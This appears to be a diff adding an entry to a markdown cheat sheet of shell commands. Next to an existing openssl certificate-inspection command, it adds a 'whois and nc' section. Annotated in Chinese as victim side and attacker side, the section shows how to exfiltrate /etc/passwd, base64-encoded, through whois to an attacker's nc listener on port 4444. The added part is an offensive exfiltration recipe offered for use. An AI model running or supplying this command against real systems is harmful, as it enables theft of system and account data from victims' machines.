@@ -18,3 +18,12 @@ shell commands
     ```
     openssl x509 -text -in [server.pem]
     ```
+### whois and nc
+  * 客户端(被攻击者)：
+    ```
+    whois -h [server_ip] -p 4444 `cat /etc/passwd | base64`
+    ```
+  * 服务端(攻击者)：
+    ```
+	nc -l -p 4444
+    ```
